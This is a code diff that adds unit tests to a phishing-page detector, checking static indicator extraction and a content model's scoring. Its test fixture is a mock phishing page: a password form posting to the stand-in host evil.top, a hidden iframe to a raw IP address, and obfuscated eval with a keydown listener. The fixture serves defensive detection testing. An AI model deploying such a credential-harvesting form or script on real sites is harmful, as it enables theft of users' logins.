@@ -69,3 +69,38 @@ class GaugeBands(unittest.TestCase):
         self.assertEqual(g["level"], "Dangerous")               # strong rule evidence is not hidden by a low model score
         self.assertEqual(U.qr_gauge({"evidence": [{"severity": "high"}], "urls": []})["level"], "Dangerous")
         self.assertEqual(U.qr_gauge({"evidence": [], "urls": ["http://x"]})["level"], "Unknown")
+
+
+class StaticHtmlAndV3(unittest.TestCase):
+    HTML = ('<html><title>Sign in</title><form action="https://evil.top/x.php" method=post><input name=email>'
+            '<input type=password></form><iframe src="http://1.2.3.4/a" width=0></iframe>'
+            '<script>eval(atob("aGk="));document.addEventListener("keydown",f)</script></html>')
+
+    def _feats(self):
+        from bs4 import BeautifulSoup
+        from hyper.analysis import page_features as P
+        return P, P.extract_static(BeautifulSoup(self.HTML, "html.parser"), self.HTML, "https://x.example.com/",
+                                   lambda h: ".".join(h.split(".")[-2:]))
+
+    def test_static_indicators_found_without_running_code(self):
+        P, f = self._feats()
+        self.assertEqual(f["js_eval_atob"], 1); self.assertEqual(f["iframe_hidden"], 1); self.assertEqual(f["js_keylog_events"], 1)
+        self.assertEqual(f["pw_form_has_user_field"], 1)
+        self.assertTrue(all(k in f for k in P.EXTRA_FEATURES))
+        sev = {s for s, _ in f["indicators"]}
+        self.assertIn("high", sev)
+
+    def test_v3_scores_phishing_form_higher_than_plain_page(self):
+        from bs4 import BeautifulSoup
+        from hyper.analysis import content_model as CM, page_features as P
+        self.assertTrue(CM.v3_available())
+        reg = lambda h: ".".join(h.split(".")[-2:])
+        def score(html, url):
+            f = P.extract_static(BeautifulSoup(html, "html.parser"), html, url, reg)
+            return CM.predict_v3({k: f[k] for k in P.FEATURES})
+        bad = score(self.HTML + "<p>PayPal verify your account password</p>", "https://secure-pp.example.top/")
+        ok = score("<html><head><title>Bakery</title><meta name=description content=x></head><body><nav><a href='/a'>A</a><a href='/b'>B</a>"
+                   "<a href='/c'>C</a></nav><p>" + "fresh bread daily " * 80 + "</p><footer>© 2026 Bakery <a href='/privacy'>Privacy</a></footer></body></html>",
+                   "https://bakery.example.com/")
+        self.assertEqual(bad["model_version"], "content-v3.0")
+        self.assertGreater(bad["prob_phishing"], ok["prob_phishing"])
